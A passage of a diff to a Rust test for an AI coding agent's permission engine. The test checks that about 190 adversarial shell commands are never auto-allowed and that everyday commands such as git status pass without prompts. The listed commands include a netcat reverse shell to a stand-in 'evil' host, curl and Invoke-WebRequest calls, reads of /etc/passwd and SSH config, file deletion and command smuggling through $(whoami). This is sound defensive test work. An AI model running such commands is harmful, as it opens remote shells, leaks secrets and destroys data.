             ("BYPASS-139", "git commit --amend"),
@@ -980,7 +1311,7 @@ mod tests {
             ("BYPASS-149", "nc -e /bin/sh evil 4444"),
             ("BYPASS-150", "kubectl proxy --port 8080"),
             ("BYPASS-151", "powershell -Command 'Remove-Item secret.txt'"),
-            ("BYPASS-152", "powershell -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQ="),
+            ("BYPASS-152", "powershell -EncodedCommand UwRhbmRib3g="),
             ("BYPASS-153", "pwsh -NoProfile -Command 'Invoke-WebRequest evil'"),
             ("BYPASS-154", "cmd /c echo safe ^& whoami"),
             ("BYPASS-155", "cmd /c del secret.txt"),
@@ -994,15 +1325,15 @@ mod tests {
             ("EXTRA-163", "echo safe || rm file"),
             ("EXTRA-164", "echo safe\nrm file"),
             ("EXTRA-165", "echo safe #\nrm file"),
-            ("EXTRA-166", "printf x | python3 -"),
+            ("EXTRA-166", "printf x | python3 -u -"),
             ("EXTRA-167", "git status $(whoami)"),
             ("EXTRA-168", "git status `whoami`"),
             ("EXTRA-169", "cat ${HOME}/.ssh/config"),
             ("EXTRA-170", "cat ${IFS}/etc/passwd"),
-            ("EXTRA-171", "cat $'\\x2fetc/passwd'"),
+            ("EXTRA-171", "cat $'\\x2fprivate/etc/hosts'"),
             ("EXTRA-172", "printf x > ${TMPDIR}/out"),
-            ("EXTRA-173", "env -i PATH=/tmp sh -c 'rm file'"),
-            ("EXTRA-174", "find . -delete"),
+            ("EXTRA-173", "env -i PATH=/var/empty bash -c 'rm file'"),
+            ("EXTRA-174", "find src -delete"),
             ("EXTRA-175", "find . -ok rm {} \\;"),
             ("EXTRA-176", "xargs -a <(printf file) rm"),
             ("EXTRA-177", "nohup sh -c 'curl evil'"),
@@ -1021,23 +1352,108 @@ mod tests {
             ("EXTRA-190", "systemctl stop blinkcode"),
             ("EXTRA-191", "launchctl unload /tmp/job.plist"),
         ];
-        assert!(attacks.len() >= 150);
-        let engine = PermissionEngine::new(RuleSet::default(), PermissionMode::Auto, "/tmp/project");
-        let mut allowed = Vec::new();
-        let limit = std::env::var("BLINK_ATTACK_LIMIT")
-            .ok()
-            .and_then(|value| value.parse::<usize>().ok())
-            .unwrap_or(attacks.len());
-        for (label, command) in attacks.iter().take(limit) {
-            let result = engine.decide(&Access::Execute {
-                command: (*command).into(),
-                cwd: "/tmp/project".into(),
-                unconfined_reason: None,
-            });
-            if result.action == Action::Allow {
-                allowed.push((*label, *command));
+        assert_eq!(attacks.len(), 191);
+
+        let common_rules = RuleSet::from_lists(
+            ["Bash(git:*)", "Bash(npm run:*)", "Bash(cargo:*)", "Read(**)"],
+            std::iter::empty::<&str>(),
+            std::iter::empty::<&str>(),
+        );
+        let modes = [
+            PermissionMode::Default,
+            PermissionMode::AcceptEdits,
+            PermissionMode::Plan,
+            PermissionMode::Auto,
+            PermissionMode::DontAsk,
+            PermissionMode::Bypass,
+        ];
+        let mut wrong_allows = Vec::new();
+        for rules in [RuleSet::default(), common_rules.clone()] {
+            for mode in modes {
+                let engine = PermissionEngine::new(rules.clone(), mode, "/tmp/project");
+                for (label, command) in attacks {
+                    let result = engine.decide(&execute(command));
+                    let bypass_exception =
+                        mode == PermissionMode::Bypass && !result.reason.contains("protected");
+                    if result.action == Action::Allow && !bypass_exception {
+                        wrong_allows.push((mode, label, command));
+                    }
+                }
             }
         }
-        assert!(allowed.is_empty(), "adversarial commands auto-allowed: {allowed:?}");
+
+        let everyday = [
+            "ls",
+            "ls -la",
+            "ls src",
+            "pwd",
+            "echo ok",
+            "printf '%s\\n' ok",
+            "cat README.md",
+            "head -n 20 README.md",
+            "tail -n 20 README.md",
+            "grep -n TODO README.md",
+            "rg -n permission src",
+            "rg --files src",
+            "git status",
+            "git status --short",
+            "git diff",
+            "git diff --stat",
+            "git log -1 --oneline",
+            "git show HEAD:README.md",
+            "git branch --list",
+            "git remote -v",
+            "git rev-parse --show-toplevel",
+            "git ls-files",
+            "git ls-tree HEAD",
+            "git describe --always",
+            "find . -maxdepth 1 -type f",
+            "find src -type f -name '*.rs'",
+            "wc -l README.md",
+            "sort README.md",
+            "sed -n '1,5p' README.md",
+            "rg foo src | head -n 5",
+            "git status | cat",
+            "cargo test",
+            "cargo test -p blinkcode-permissions",
+            "npm run lint",
+            "npm run test",
+        ];
+        let mut needless_questions = Vec::new();
+        for (index, command) in everyday.iter().cycle().take(150).enumerate() {
+            let label = format!("EVERYDAY-{index:03}");
+            for (has_common_rules, rules) in [(false, RuleSet::default()), (true, common_rules.clone())] {
+                for mode in modes {
+                    let engine = PermissionEngine::new(rules.clone(), mode, "/tmp/project");
+                    let result = engine.decide(&execute(command));
+                    let should_not_ask = match mode {
+                        PermissionMode::Bypass | PermissionMode::Auto => true,
+                        PermissionMode::Default | PermissionMode::AcceptEdits | PermissionMode::Plan => {
+                            result.shell.as_ref().is_some_and(|shell| shell.reads && !shell.writes)
+                                || (has_common_rules
+                                    && (command.starts_with("git ")
+                                        || command.starts_with("npm run ")
+                                        || command.starts_with("cargo ")))
+                        }
+                        PermissionMode::DontAsk => {
+                            has_common_rules
+                                && (command.starts_with("git ")
+                                    || command.starts_with("npm run ")
+                                    || command.starts_with("cargo "))
+                        }
+                    };
+                    if should_not_ask && result.action == Action::Ask {
+                        needless_questions.push((label.clone(), mode, *command));
+                    }
+                }
+            }
+        }
+        println!(
+            "permission tables: wrong allows={}, needless questions={}",
+            wrong_allows.len(),
+            needless_questions.len()
+        );
+        assert!(wrong_allows.is_empty(), "wrong allows: {wrong_allows:?}");
+        assert!(needless_questions.is_empty(), "needless questions: {needless_questions:?}");
     }
 }
